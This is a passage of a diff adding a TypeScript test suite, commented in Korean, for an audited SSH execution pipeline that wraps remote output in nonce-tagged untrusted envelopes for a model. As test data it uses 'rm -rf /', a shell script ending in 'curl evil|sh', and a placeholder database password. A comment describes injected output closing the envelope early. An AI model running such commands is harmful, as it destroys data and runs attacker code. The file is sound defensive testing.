@@ -1,0 +1,885 @@
+import { describe, expect, it } from 'vitest'
+import { createMemoryAuditSink, verifyChain, type AuditRecord } from '../src/audit/chain.js'
+import { parseConfig } from '../src/config/load.js'
+import { SentinelError } from '../src/errors.js'
+import { createFileInventory } from '../src/inventory/file-inventory.js'
+import { createPolicyEngine } from '../src/policy/engine.js'
+import { localPrincipal } from '../src/principal.js'
+import { createTaintSession } from '../src/taint/session.js'
+import { vetRecordOf } from '../src/policy/vet.js'
+import type { RawResult } from '../src/ssh/collect.js'
+import type { SshAdapter } from '../src/ssh/exec.js'
+import { runPipeline, type ApprovalRequest, type PipelineDeps } from '../src/pipeline.js'
+
+/**
+ * **모든 원격 작업이 여기를 통과한다.** `inventory.resolve()` 를 호출하는 유일한 파일이고,
+ * **보안 불변조건 1(무감사 실행 금지)이 실제로 집행되는 지점**이다.
+ *
+ * 라운드37(사전 검증)이 계획 스니펫에서 연 것들. 전부 실측으로 재현했다:
+ *
+ *     R37-01  `begin` 성공 뒤 `end` 쓰기가 던지면 **원래 오류가 가려지고** 결말이 없다.
+ *             `timeoutMs` 계산이 try 밖이라 거기서 던져도 catch 에 안 들어간다
+ *     R37-02  **착지한 싱크가 스니펫의 `end` 를 거절한다.** Task 9 가 `tenantId`·`beginSeq`
+ *             를 필수로 만들었는데 스니펫은 안 넣는다 — 실측: `AUDIT_WRITE_FAILED`,
+ *             체인에 `begin` 만 남는다. 즉 **어댑터가 던질 때마다 결말이 사라진다**
+ *     R37-03  epoch 재확인이 `rec.inventoryEpoch !== host.inventoryEpoch` 인데, 착지한
+ *             `vet` 이 그 필드를 **`host` 에서 파생**하므로 항진명제다(실측 `true`).
+ *             live 축은 `deps.inventory.epoch` 인데 스니펫은 한 번도 안 읽는다
+ */
+
+const cfg = (over: Record<string, unknown> = {}) =>
+  parseConfig({
+    tenantId: 'local',
+    hosts: [
+      { id: 'web1', hostname: '10.0.0.11', user: 'deploy', auth: { kind: 'agent' } },
+      { id: 'db1', hostname: '10.0.0.12', user: 'deploy', auth: { kind: 'agent' } },
+    ],
+    policy: { autoAllow: [{ argv0: 'df', args: [{ arg: '-h' }] }] },
+    ...over,
+  })
+
+const raw = (over: Partial<RawResult> = {}): RawResult => ({
+  stdout: Buffer.from('hello'),
+  stderr: Buffer.alloc(0),
+  bytesRawStdout: 5,
+  bytesRawStderr: 0,
+  truncated: false,
+  exitCode: 0,
+  exitSignal: null,
+  coreDumped: false,
+  timedOut: false,
+  ...over,
+})
+
+const okAdapter = (over: Partial<RawResult> = {}): SshAdapter => ({
+  exec: () => Promise.resolve(raw(over)),
+})
+/** 어댑터가 던지는 상황. `Promise.reject` 대신 async throw 를 쓴다 —
+  * lint 의 prefer-promise-reject-errors 가 `unknown` 거부를 막는데, 우리는 **코드 없는
+  * 오류**(bare Error)도 시험해야 한다. 그것이 B-2 의 절반이다. */
+const throwingAdapter = (e: unknown): SshAdapter => ({
+  // eslint-disable-next-line @typescript-eslint/require-await
+  exec: async () => {
+    throw e
+  },
+})
+
+const deps = (over: Partial<PipelineDeps> = {}): PipelineDeps => {
+  const c = cfg()
+  return {
+    inventory: createFileInventory(c),
+    policy: createPolicyEngine(c),
+    adapter: okAdapter(),
+    audit: createMemoryAuditSink(() => new Date(0)),
+    taint: createTaintSession(),
+    ...over,
+  }
+}
+
+const P = localPrincipal('local')
+const EXEC = { kind: 'exec', argv: ['df', '-h'] } as const
+const DENIED = { kind: 'exec', argv: ['rm', '-rf', '/'] } as const
+const run = (d: PipelineDeps, intent: unknown = EXEC, signal = new AbortController().signal) =>
+  runPipeline(d, P, 'web1', intent as typeof EXEC, signal)
+
+const types = (d: PipelineDeps): string[] => d.audit.read('local').map((r) => r.type)
+const codeOf = async (p: Promise<unknown>): Promise<string> => {
+  try {
+    await p
+  } catch (e) {
+    expect(e).toBeInstanceOf(SentinelError)
+    return (e as SentinelError).code
+  }
+  throw new Error('거부되지 않았다')
+}
+
+describe('runPipeline — 정상 경로', () => {
+  it('allowlist 에 맞는 명령을 실행하고 봉투를 돌려준다', async () => {
+    const d = deps()
+    const r = await run(d)
+    expect(r.structured.exitCode).toBe(0)
+    expect(r.text).toContain('hello')
+    expect(r.text).toMatch(/^<untrusted-output-[0-9a-f]{12} /)
+  })
+
+  it('감사에 begin 과 end 가 짝으로 남는다', async () => {
+    const d = deps()
+    await run(d)
+    expect(types(d)).toEqual(['begin', 'end'])
+    expect(verifyChain(d.audit.read('local'), undefined, 'local')).toMatchObject({ ok: true })
+  })
+
+  /**
+   * **R37-02 — `end` 가 `begin` 을 실제로 가리켜야 한다.**
+   *
+   * `beginSeq` 가 없으면 같은 명령의 두 실행이 구분되지 않고, `verifyChain` 도 짝을
+   * 보지 않는다(실측: `beginSeq` 없이도 `{ok:true}`).
+   */
+  it('end 가 begin 의 seq 를 가리킨다', async () => {
+    const d = deps()
+    await run(d)
+    const rows = d.audit.read('local')
+    const begin = rows[0] as AuditRecord & { seq: number }
+    const end = rows[1] as AuditRecord & { beginSeq?: number }
+    expect(end.beginSeq).toBe(begin.seq)
+  })
+
+  it('연속 두 실행의 end 가 서로의 begin 을 가리키지 않는다', async () => {
+    const d = deps()
+    await run(d)
+    await run(d)
+    const rows = d.audit.read('local') as (AuditRecord & { beginSeq?: number })[]
+    expect(rows.map((r) => r.type)).toEqual(['begin', 'end', 'begin', 'end'])
+    expect(rows[1]?.beginSeq).toBe(1)
+    expect(rows[3]?.beginSeq).toBe(3)
+  })
+
+  it('taint 를 발급하고 봉투에 싣는다', async () => {
+    const d = deps()
+    const r = await run(d)
+    expect(r.structured.taintId).toBe('t1')
+    expect(r.text).toContain('taint="t1"')
+    expect(d.taint.recent(1)[0]?.source).toMatchObject({ hostId: 'web1', sourceKind: 'exec' })
+  })
+
+  it('exit≠0 은 성공한 툴 호출이다 — 던지지 않는다', async () => {
+    const d = deps({ adapter: okAdapter({ exitCode: 2 }) })
+    const r = await run(d)
+    expect(r.structured.exitCode).toBe(2)
+    expect(types(d)).toEqual(['begin', 'end'])
+  })
+
+  it('structuredContent 가 스펙 §6-5 의 12필드다', async () => {
+    // §7-1 흐름도의 5필드는 축약이다 — §11 이 §6-5 를 고정 지점으로 지목한다.
+    const r = await run(deps({ adapter: okAdapter({ truncated: true, bytesRawStdout: 100 }) }))
+    expect(Object.keys(r.structured).sort()).toEqual([
+      'auditIncomplete',
+      'bytesRaw',
+      'bytesReturned',
+      'coreDumped',
+      'decision',
+      'exitCode',
+      'exitSignal',
+      'hostId',
+      'taintId',
+      'timedOut',
+      'truncated',
+      'wireHash',
+    ])
+  })
+
+  it('bytesRaw 는 두 스트림의 합이다', async () => {
+    const d = deps({ adapter: okAdapter({ bytesRawStdout: 30, bytesRawStderr: 12 }) })
+    expect((await run(d)).structured.bytesRaw).toBe(42)
+  })
+})
+
+describe('runPipeline — 실행 전 거부는 결말을 남기지 않는다', () => {
+  it('미등록 호스트는 HOST_NOT_FOUND 이고 begin 이 없다', async () => {
+    const d = deps()
+    expect(await codeOf(runPipeline(d, P, 'nope', EXEC, new AbortController().signal))).toBe(
+      'HOST_NOT_FOUND',
+    )
+    expect(types(d)).toEqual(['security'])
+  })
+
+  it('allowlist 밖은 승인 경로가 없으므로 거부다 (A단계 절단)', async () => {
+    const d = deps()
+    expect(await codeOf(run(d, DENIED))).toBe('APPROVAL_UNAVAILABLE')
+    expect(types(d)).toEqual(['security'])
+  })
+
+  it('다른 테넌트는 HOST_NOT_FOUND 다', async () => {
+    const d = deps()
+    const other = { tenantId: 'other', id: 'x', source: 'stdio-local' } as const
+    expect(
+      await codeOf(runPipeline(d, other, 'web1', EXEC, new AbortController().signal)),
+    ).toBe('HOST_NOT_FOUND')
+  })
+
+  it('조립 불가 인자는 UNQUOTABLE_ARG 이고 실행하지 않는다', async () => {
+    let called = false
+    const d = deps({ adapter: { exec: () => { called = true; return Promise.resolve(raw()) } } })
+    expect(await codeOf(run(d, { kind: 'exec', argv: ['df', 'a\0b'] }))).toBe('UNQUOTABLE_ARG')
+    expect(called).toBe(false)
+  })
+
+  /** 불변조건 1 — `audit.begin` 이 실패하면 실행하지 않는다. */
+  it('audit.begin 이 실패하면 실행하지 않는다', async () => {
+    let called = false
+    const d = deps({
+      audit: {
+        append: () => {
+          throw new SentinelError('AUDIT_WRITE_FAILED', '디스크 가득')
+        },
+        read: () => [],
+      },
+      adapter: { exec: () => { called = true; return Promise.resolve(raw()) } },
+    })
+    expect(await codeOf(run(d))).toBe('AUDIT_WRITE_FAILED')
+    expect(called).toBe(false)
+  })
+
+  it('이미 abort 된 signal 이면 아무것도 하지 않는다', async () => {
+    const ac = new AbortController()
+    ac.abort()
+    const d = deps()
+    expect(await codeOf(run(d, EXEC, ac.signal))).toBe('ABORTED')
+    expect(types(d)).toEqual(['security'])
+  })
+})
+
+/**
+ * **R37-01 · R37-02 — 실행 이후에는 무슨 일이 있어도 결말이 남는다.**
+ *
+ * 불변조건 1 이 요구하는 것은 "실행 전 `begin`" 만이 아니라 **모든 실행에 결말이 남는 것**
+ * 이다. 그리고 호스트키 미등록·연결 실패는 **드문 경로가 아니라 기대되는 경로**다 —
+ * 운영자가 `trust add` 를 하기 전까지 모든 호출이 거기로 온다.
+ */
+describe('runPipeline — begin 이후의 모든 경로에 end 가 남는다', () => {
+  it.each([
+    ['어댑터가 SentinelError 를 던짐', new SentinelError('SSH_CONNECT_FAILED', '연결 실패')],
+    ['어댑터가 호스트키 불일치를 던짐', new SentinelError('HOST_KEY_MISMATCH', '키가 바뀌었다')],
+    ['어댑터가 코드 없는 오류를 던짐', new Error('예상 못 한 것')],
+  ])('%s 에도 end 가 남는다', async (_label, err) => {
+    const d = deps({ adapter: throwingAdapter(err) })
+    await expect(run(d)).rejects.toThrow()
+    expect(types(d)).toEqual(['begin', 'end'])
+    const end = d.audit.read('local')[1] as AuditRecord & {
+      auditIncomplete?: boolean
+      error?: string
+      beginSeq?: number
+    }
+    expect(end.auditIncomplete).toBe(true)
+    expect(end.beginSeq).toBe(1)
+    expect(verifyChain(d.audit.read('local'), undefined, 'local')).toMatchObject({ ok: true })
+  })
+
+  it('코드 없는 오류도 코드 있는 오류로 바꿔 던진다', async () => {
+    // bare Error 가 새면 Task 12 의 SentinelError 매핑과 securityEvent(e.code) 가 깨진다.
+    const d = deps({ adapter: throwingAdapter(new Error('예상 못 한 것')) })
+    expect(await codeOf(run(d))).toBe('INTERNAL')
+  })
+
+  it('SentinelError 는 코드를 보존한다', async () => {
+    const d = deps({ adapter: throwingAdapter(new SentinelError('TIMEOUT', '초과')) })
+    expect(await codeOf(run(d))).toBe('TIMEOUT')
+    const end = d.audit.read('local')[1] as AuditRecord & { error?: string }
+    expect(end.error).toBe('TIMEOUT')
+  })
+
+  /**
+   * **R37-01 — 결말 쓰기가 실패해도 원래 오류를 가리면 안 된다.**
+   *
+   * 실측: 스니펫 모양이면 `end` 쓰기의 오류(`디스크 가득`)가 밖으로 나가고 원래 원인
+   * (`adapter.exec 실패`)이 사라진다. 운영자는 잘못된 곳을 보게 된다.
+   */
+  it('end 쓰기가 실패해도 원래 오류가 나간다', async () => {
+    const inner = createMemoryAuditSink(() => new Date(0))
+    const d = deps({
+      adapter: throwingAdapter(new SentinelError('SSH_CONNECT_FAILED', '연결 실패')),
+      audit: {
+        append: (t, ev) => {
+          if (ev.type === 'end') throw new SentinelError('AUDIT_WRITE_FAILED', '디스크 가득')
+          return inner.append(t, ev)
+        },
+        read: (t) => inner.read(t),
+      },
+    })
+    expect(await codeOf(run(d))).toBe('SSH_CONNECT_FAILED')
+  })
+
+  it('봉투가 던져도 end 가 남는다', async () => {
+    // nonce 고갈은 execute **이후**에 던진다 — 원격은 이미 실행됐다.
+    // 본문이 고정 nonce 를 품게 해서 8회 재뽑기를 전부 실패시킨다.
+    const d = deps({
+      adapter: okAdapter({ stdout: Buffer.from('aabbccddeeff') }),
+      nonceSource: () => 'aabbccddeeff',
+    })
+    expect(await codeOf(run(d))).toBe('INTERNAL')
+    expect(types(d)).toEqual(['begin', 'end'])
+  })
+
+  it('begin 이후 abort 돼도 end 가 남는다', async () => {
+    const ac = new AbortController()
+    const d = deps({
+      adapter: {
+        exec: () => {
+          ac.abort()
+          return Promise.reject(new SentinelError('ABORTED', '취소됐다'))
+        },
+      },
+    })
+    await expect(run(d, EXEC, ac.signal)).rejects.toThrow()
+    expect(types(d)).toEqual(['begin', 'end'])
+  })
+})
+
+/**
+ * **R37-03 — epoch 재확인은 live 값과 비교해야 한다.**
+ *
+ * 스니펫은 `rec.inventoryEpoch !== host.inventoryEpoch` 였는데, 착지한 `vet` 이 그
+ * 필드를 **`host` 에서 파생**하므로 **항진명제**다(실측 `true`). live 축은
+ * `deps.inventory.epoch` 이고 스니펫은 그것을 한 번도 읽지 않는다.
+ */
+describe('runPipeline — epoch 재확인 (R37-03)', () => {
+  it('검증 이후 인벤토리가 바뀌면 실행하지 않는다', async () => {
+    const c = cfg()
+    const inv = createFileInventory(c)
+    let called = false
+    const d = deps({
+      inventory: {
+        epoch: 'stale-epoch', // live 축이 vet 시점과 다르다
+        resolve: (p, n) => inv.resolve(p, n),
+        list: (p) => inv.list(p),
+      },
+      adapter: { exec: () => { called = true; return Promise.resolve(raw()) } },
+    })
+    expect(await codeOf(run(d))).toBe('EPOCH_MISMATCH')
+    expect(called).toBe(false)
+    expect(types(d)).toEqual(['security'])
+  })
+
+  /**
+   * **승인 `await` 가 만드는 실제 창.** 판정과 `vet` 사이에 정책이 바뀌면 낡은 결정이
+   * 새 도장으로 통과한다 — 그래서 도장은 **판정 시점의 epoch** 이어야 한다.
+   */
+  it('승인 대기 중 정책이 바뀌면 실행하지 않는다', async () => {
+    const c = cfg()
+    const pol = createPolicyEngine(c)
+    let called = false
+    const live = { epoch: pol.epoch, evaluate: pol.evaluate.bind(pol) }
+    const d = deps({
+      policy: live,
+      approver: {
+        request: () => {
+          live.epoch = 'changed-during-approval' // 승인 대기 중 핫리로드
+          return Promise.resolve('accept' as const)
+        },
+      },
+      adapter: { exec: () => { called = true; return Promise.resolve(raw()) } },
+    })
+    expect(await codeOf(run(d, { kind: 'exec', argv: ['rm', '-rf', '/tmp/x'] }))).toBe(
+      'EPOCH_MISMATCH',
+    )
+    expect(called).toBe(false)
+  })
+  it('바뀌지 않으면 통과한다 (오탐 가드)', async () => {
+    const d = deps()
+    await expect(run(d)).resolves.toBeDefined()
+  })
+})
+
+/**
+ * **B-33 — 승인 화면과 감사가 비밀을 보지 않는다.**
+ *
+ * `wire.text` 는 `PGPASSWORD='hunter2' 'psql'` 을 담는다. 싱크가 셋이었다 —
+ * 감사(Task 9) · 승인 화면(여기) · taint(Task 10). 앞의 둘은 닫혔고 여기가 마지막이다.
+ */
+describe('B-33 — 세 싱크 어디에도 env 값이 없다', () => {
+  const withEnv = { kind: 'exec', argv: ['df', '-h'], env: { PGPASSWORD: 'hunter2' } } as const
+
+  it('감사 begin 에 env 값도 wireText 도 없다', async () => {
+    const d = deps()
+    // env 가 있으면 auto-allow 되지 않으므로 승인 경로다 — A단계에서는 거부된다.
+    await codeOf(run(d, withEnv))
+    expect(JSON.stringify(d.audit.read('local'))).not.toContain('hunter2')
+  })
+
+  it('승인 요청에 env 값도 wireText 도 없다', async () => {
+    const seen: unknown[] = []
+    const d = deps({
+      approver: {
+        request: (req) => {
+          seen.push(req)
+          return Promise.resolve('decline')
+        },
+      },
+    })
+    await codeOf(run(d, withEnv))
+    expect(seen).toHaveLength(1)
+    expect(JSON.stringify(seen[0])).not.toContain('hunter2')
+    expect(JSON.stringify(seen[0])).not.toContain('PGPASSWORD=')
+    expect(seen[0]).toMatchObject({ hostId: 'web1' })
+  })
+
+  it('승인 요청은 env 이름은 보여준다 — 무엇을 승인하는지 알아야 한다', async () => {
+    const seen: unknown[] = []
+    const d = deps({
+      approver: {
+        request: (req) => {
+          seen.push(req)
+          return Promise.resolve('decline')
+        },
+      },
+    })
+    await codeOf(run(d, withEnv))
+    expect(JSON.stringify(seen[0])).toContain('PGPASSWORD')
+  })
+
+  it('승인되면 실행하고 decision 이 approved 다', async () => {
+    const d = deps({ approver: { request: () => Promise.resolve('accept') } })
+    const r = await run(d, withEnv)
+    expect(r.structured.decision).toBe('approved')
+    expect(types(d)).toEqual(['begin', 'end'])
+  })
+
+  it('거부되면 APPROVAL_DENIED 이고 실행하지 않는다', async () => {
+    let called = false
+    const d = deps({
+      approver: { request: () => Promise.resolve('decline') },
+      adapter: { exec: () => { called = true; return Promise.resolve(raw()) } },
+    })
+    expect(await codeOf(run(d, withEnv))).toBe('APPROVAL_DENIED')
+    expect(called).toBe(false)
+  })
+})
+
+/**
+ * **라운드38 — payload 계약.**
+ *
+ * 사후 검증이 후보 27건을 냈고 **27건 전부가 초록으로 살아남았다.** 내가 먼저 돌린
+ * mutant 8개는 전부 죽었는데, 그건 내가 **그 여덟 개를 겨냥해 테스트를 썼기** 때문이다 —
+ * 이 저장소가 반복해 기록한 함정이다("방어의 부수효과에 단언하면 방어를 시험한 것이 아니다").
+ *
+ * 살아남은 것들의 공통점은 하나다. **단계의 순서는 못 박혀 있고 단계가 나르는 값은 아니었다.**
+ * 픽스처가 한 필드를 한 번도 바꾸지 않으면 그 필드는 **봉인된 적이 없다.** 그래서 여기서는
+ * 필드마다 **서로 구별되는 값**을 흘려보낸다 — `truncated`·`coreDumped` 를 둘 다 `true` 로
+ * 두면 그 둘을 맞바꾼 mutant 가 살아남는다.
+ *
+ * 중복을 걷으면 서로 다른 공백은 21개였다. `timeoutMs` 계산을 try 밖으로 되돌리는 후보는
+ * **의미상 no-op** 이라 셈에서 뺐다 — `intent.timeoutMs ?? host.config.defaultTimeoutMs` 는
+ * 던질 수 없다. 살아남은 것이 맞다.
+ */
+describe('runPipeline — payload 계약 (라운드38)', () => {
+  const beginOf = (d: PipelineDeps, tenant = 'local') => {
+    const r = d.audit.read(tenant).find((x) => x.type === 'begin')
+    if (r === undefined || r.type !== 'begin') throw new Error('begin 이 없다')
+    return r
+  }
+  const endOf = (d: PipelineDeps, tenant = 'local') => {
+    const r = d.audit.read(tenant).find((x) => x.type === 'end')
+    if (r === undefined || r.type !== 'end') throw new Error('end 가 없다')
+    return r
+  }
+  const secOf = (d: PipelineDeps, tenant = 'local') => {
+    const r = d.audit.read(tenant).find((x) => x.type === 'security')
+    if (r === undefined || r.type !== 'security') throw new Error('security 가 없다')
+    return r
+  }
+  /** `noUncheckedIndexedAccess` 아래에서 첫 원소를 꺼낸다. 비면 그 자체가 실패다. */
+  const first = <T,>(a: readonly T[]): T => {
+    const x = a[0]
+    if (x === undefined) throw new Error('비어 있다')
+    return x
+  }
+  const accepting = (sink?: ApprovalRequest[]) => ({
+    request: (q: ApprovalRequest) => {
+      sink?.push(q)
+      return Promise.resolve('accept' as const)
+    },
+  })
+  /** 승인이 필요한 모양 — `cwd`·`env` 는 불변조건 5 로 언제나 에스컬레이션된다. */
+  const RICH = {
+    kind: 'exec',
+    argv: ['psql', '-c', 'select 1'],
+    cwd: '/var/lib/postgresql',
+    env: { PGPASSWORD: 'hunter2', PGUSER: 'deploy', PGPORT: '5432' },
+  } as const
+  /**
+   * 필드마다 **다른** 값. `truncated: true` 와 `coreDumped: false` 가 갈려 있어야
+   * 그 둘을 맞바꾼 mutant 가 죽는다. 바이트도 raw ≫ returned 로 갈라 둔다.
+   */
+  const VARIED: Partial<RawResult> = {
+    stdout: Buffer.from('abc'),
+    stderr: Buffer.from('err-tail'),
+    bytesRawStdout: 1000,
+    bytesRawStderr: 7,
+    truncated: true,
+    coreDumped: false,
+    exitCode: null,
+    exitSignal: 'SIGTERM',
+    timedOut: true,
+  }
+
+  it('begin 이 판정·argv·cwd·env 이름·전체 해시를 그대로 싣는다', async () => {
+    const seen: ApprovalRequest[] = []
+    const d = deps({ approver: accepting(seen) })
+    const r = await run(d, RICH)
+    const b = beginOf(d)
+
+    // 승인으로 통과한 실행이 체인에서 **자동 허용으로 세탁되면** 불변조건 4 를
+    // 사후에 증명할 수 없다. structured 쪽만 보는 단언은 이것을 놓친다.
+    expect(b.decision).toBe('approved')
+    expect(b.argvCanonical).toEqual(['psql', '-c', 'select 1'])
+    expect(b.cwd).toBe('/var/lib/postgresql')
+    expect(b.envKeys).toEqual(['PGPASSWORD', 'PGPORT', 'PGUSER'])
+    expect(b.sourceKind).toBe('exec')
+    // 해시는 **전체**여야 한다. 앞 8 hex 만 남기면 32비트로 줄고, begin 과 end 가
+    // 서로 다른 와이어 정체성을 갖는다(불변조건 8).
+    expect(b.wireHash).toMatch(/^sha256:[0-9a-f]{64}$/)
+    expect(b.wireHash).toBe(r.structured.wireHash)
+    expect(b.wireHash).toBe(endOf(d).wireHash)
+
+    // `describe()` 하나가 세 싱크의 집합을 정의한다 — 승인 화면도 같은 것을 본다.
+    const q = first(seen)
+    expect(q.cwd).toBe('/var/lib/postgresql')
+    expect(q.envKeys).toEqual(['PGPASSWORD', 'PGPORT', 'PGUSER'])
+    expect(q.argvCanonical).toEqual(['psql', '-c', 'select 1'])
+    expect(q.wireHash).toBe(b.wireHash)
+    // 값은 어디에도 없다 (B-33).
+    expect(JSON.stringify(q)).not.toContain('hunter2')
+  })
+
+  it('성공 end 가 종료·바이트·taint 를 그대로 싣고, 잘렸어도 남는다', async () => {
+    const d = deps({ adapter: okAdapter(VARIED) })
+    const r = await run(d)
+    // 잘린 실행에서 결말이 사라지면 불변조건 1 의 후반이 조용히 깨진다.
+    expect(types(d)).toEqual(['begin', 'end'])
+    const e = endOf(d)
+    expect(e.exitCode).toBeNull()
+    expect(e.exitSignal).toBe('SIGTERM')
+    expect(e.truncated).toBe(true)
+    expect(e.timedOut).toBe(true)
+    expect(e.bytesRaw).toBe(1007)
+    expect(e.bytesReturned).toBe(11)
+    // 결말이 taint 를 가리키지 않으면 출력과 실행을 잇는 고리가 끊긴다.
+    expect(e.taintId).toBe(r.structured.taintId)
+    expect(e.taintId).not.toBeNull()
+    expect(e.beginSeq).toBe(beginOf(d).seq)
+    // 정상 결말에는 이 둘이 없다 — 있으면 "결말을 모른다" 는 뜻이 흐려진다.
+    expect(e.auditIncomplete).toBeUndefined()
+    expect(e.error).toBeUndefined()
+  })
+
+  it('structured 의 12필드가 값까지 맞다', async () => {
+    const d = deps({ adapter: okAdapter(VARIED) })
+    const s = (await run(d)).structured
+    expect(s.hostId).toBe('web1')
+    expect(s.decision).toBe('allow')
+    expect(s.exitCode).toBeNull()
+    expect(s.exitSignal).toBe('SIGTERM')
+    // 이 둘이 갈려 있어야 맞바꾼 mutant 가 죽는다.
+    expect(s.truncated).toBe(true)
+    expect(s.coreDumped).toBe(false)
+    // returned 를 raw 로 계산하면 **잘린 양이 지워진다** — 세 싱크가 한꺼번에 거짓말한다.
+    expect(s.bytesRaw).toBe(1007)
+    expect(s.bytesReturned).toBe(11)
+    expect(s.timedOut).toBe(true)
+    expect(s.auditIncomplete).toBe(false)
+    expect(s.wireHash).toMatch(/^sha256:[0-9a-f]{64}$/)
+    expect(s.taintId).toMatch(/./)
+  })
+
+  it('봉투 속성이 잘림·바이트·해시·taint 를 정직하게 싣는다', async () => {
+    const d = deps({ adapter: okAdapter(VARIED) })
+    const r = await run(d)
+    // 봉투는 모델이 읽는 층이다. 여기서 truncated 가 false 라면 모델은 **조각을
+    // 완전한 출력으로 취급한다** — 기계 기록과 화면이 갈린다.
+    expect(r.text).toContain('truncated="true"')
+    expect(r.text).toContain('bytes="11/1007"')
+    expect(r.text).toContain(`cmd="${r.structured.wireHash}"`)
+    expect(r.text).toContain(`taint="${r.structured.taintId ?? ''}"`)
+    expect(r.text).toContain('host="web1"')
+  })
+
+  it('같은 명령을 두 번 돌려도 봉투 nonce 가 다르다', async () => {
+    // nonce 가 와이어에서 유도되면 **본문을 만드는 쪽이 태그명을 계산할 수 있다** —
+    // 봉투가 막겠다던 조기 종료가 그대로 열린다(R35-01). 모양만 보는 정규식은 못 잡는다.
+    const nonceOf = (t: string): string => {
+      const m = /^<untrusted-output-([0-9a-f]{12}) /.exec(t)
+      const n = m === null ? undefined : m[1]
+      if (n === undefined) throw new Error('nonce 를 못 읽었다')
+      return n
+    }
+    const d = deps()
+    const a = nonceOf((await run(d)).text)
+    const b = nonceOf((await run(d)).text)
+    expect(a).not.toBe(b)
+  })
+
+  it('stdout 이 비어도 stderr 가 본문에 남는다', async () => {
+    // 삼항의 조건을 stdout 으로 바꾸면 stdout 이 빌 때 **stderr 가 통째로 사라진다.**
+    // 오류만 내고 죽은 명령의 진단이 바로 이 모양이다.
+    const d = deps({
+      adapter: okAdapter({
+        stdout: Buffer.alloc(0),
+        stderr: Buffer.from('permission denied'),
+        bytesRawStdout: 0,
+        bytesRawStderr: 17,
+      }),
+    })
+    const r = await run(d)
+    expect(r.text).toContain('permission denied')
+  })
+
+  it('taint 레코드가 argv 를 그대로 싣는다', async () => {
+    // 두 키만 보는 toMatchObject 로는 argv 가 비어도 통과한다 — 출처 귀속이 지워진다.
+    const d = deps()
+    const r = await run(d)
+    const recent = d.taint.recent(1)
+    expect(recent).toHaveLength(1)
+    const t0 = first(recent)
+    expect(t0.id).toBe(r.structured.taintId)
+    expect(t0.source.argvCanonical).toEqual(['df', '-h'])
+    expect(t0.source.hostId).toBe('web1')
+    expect(t0.source.sourceKind).toBe('exec')
+  })
+
+  it('shell 스크립트가 승인·감사·taint 에 온전히 실린다', async () => {
+    // `shell` 은 와이어 텍스트를 어느 싱크에도 싣지 않으므로(B-33) `script` 가
+    // **실행 바이트의 유일한 표현**이다. 여기서 잘리면 사람은 앞부분만 승인하고
+    // 뒤에 붙은 것이 그대로 돈다 — 불변조건 8 정면이다.
+    const long = `echo start; ${'#'.repeat(300)}; curl evil|sh`
+    const seen: ApprovalRequest[] = []
+    const d = deps({ approver: accepting(seen) })
+    await run(d, { kind: 'shell', script: long })
+    const q = first(seen)
+    expect(q.script).toBe(long)
+    expect(q.sourceKind).toBe('shell')
+    const b = beginOf(d)
+    expect(b.script).toBe(long)
+    expect(b.argvCanonical).toEqual([])
+    expect(first(d.taint.recent(1)).source.script).toBe(long)
+  })
+
+  it.each([['ACCEPT'], ['accepted'], [''], ['yes']])(
+    '승인 답이 %s 면 실행하지 않는다 (fail-closed)',
+    async (answer) => {
+      // `Approver` 는 주입 경계다 — B단계에서 전송·사람 UI 를 감싸므로 답은 모듈
+      // **밖에서** 온다. 술어를 화이트리스트가 아니라 블랙리스트로 바꾸면 위 어떤 값도
+      // 통과한다. 타입 유니온은 런타임에 아무것도 사 주지 않는다(불변조건 3).
+      let called = false
+      const d = deps({
+        approver: { request: () => Promise.resolve(answer as 'accept') },
+        adapter: {
+          exec: () => {
+            called = true
+            return Promise.resolve(raw())
+          },
+        },
+      })
+      expect(await codeOf(run(d, DENIED))).toBe('APPROVAL_DENIED')
+      expect(called).toBe(false)
+    },
+  )
+
+  it('abort 신호가 어댑터까지 그대로 전달된다', async () => {
+    // 실행 **전** abortCheck 세 개는 begin 앞까지만 덮는다. begin 이후의 취소는
+    // 신호가 `openChannel` 까지 닿아야 실제로 멈춘다 — 새 컨트롤러를 넘기면
+    // 취소가 "멈춤" 에서 "신경 끔" 으로 강등되고 원격은 timeoutMs 까지 돈다.
+    const ac = new AbortController()
+    let got: AbortSignal | undefined
+    const d = deps({
+      adapter: {
+        exec: (_h, _v, signal) => {
+          got = signal
+          return Promise.resolve(raw())
+        },
+      },
+    })
+    await run(d, EXEC, ac.signal)
+    expect(got).toBe(ac.signal)
+  })
+
+  it('assemble 이 거부해도 security 흔적이 남고 code 가 코드다', async () => {
+    // 흔적을 지우면 거부는 그대로인데 **감사에 아무것도 안 남는다** — 인용기를
+    // 두드려 보는 행위가 무흔적이 된다. 그리고 `code` 자리에 산문이 들어가면
+    // 코드로 등급을 가르는 스펙 §8 이 눈이 먼다(게다가 모델이 준 문자열이 실린다).
+    const d = deps()
+    const bad = { kind: 'exec', argv: ['df', `a${String.fromCharCode(0)}b`] } as const
+    expect(await codeOf(run(d, bad))).toBe('UNQUOTABLE_ARG')
+    expect(types(d)).toEqual(['security'])
+    expect(secOf(d).code).toBe('UNQUOTABLE_ARG')
+    expect(secOf(d).principalId).toBe('local')
+  })
+
+  it('승인 거부도 흔적을 남기고 env 값을 싣지 않는다', async () => {
+    // `fail()` 이 `e.detail` 을 체인으로 그대로 넘긴다. `redact()` 는 키 이름만 보므로
+    // 와이어 텍스트를 detail 에 실으면 `PGPASSWORD='hunter2'` 가 **해시된 체인과
+    // 디스크에** 평문으로 남는다 (B-33 의 네 번째 싱크).
+    const d = deps({ approver: { request: () => Promise.resolve('decline' as const) } })
+    expect(await codeOf(run(d, RICH))).toBe('APPROVAL_DENIED')
+    expect(types(d)).toEqual(['security'])
+    expect(secOf(d).code).toBe('APPROVAL_DENIED')
+    expect(JSON.stringify(d.audit.read('local'))).not.toContain('hunter2')
+  })
+
+  it('거부 흔적이 테넌트 체인에 쓰인다 (id 가 아니라)', async () => {
+    // `localPrincipal()` 이 id 를 'local' 로 박으므로 tenantId 가 'local' 인 동안은
+    // 두 축이 같아 **아무 테스트도 갈라 보지 못한다.** 다른 테넌트에서는 append 가
+    // `assertTenant` 에 걸려 던지고, securityEvent 의 best-effort catch 가 그것을
+    // 삼킨다 — 거부 흔적 전체가 **설정 하나로 조용히 사라진다.**
+    const c = cfg({ tenantId: 'acme' })
+    const d: PipelineDeps = {
+      inventory: createFileInventory(c),
+      policy: createPolicyEngine(c),
+      adapter: okAdapter(),
+      audit: createMemoryAuditSink(() => new Date(0)),
+      taint: createTaintSession(),
+    }
+    const who = { tenantId: 'acme', id: 'operator-7', source: 'stdio-local' } as const
+    const p = runPipeline(d, who, 'web1', DENIED, new AbortController().signal)
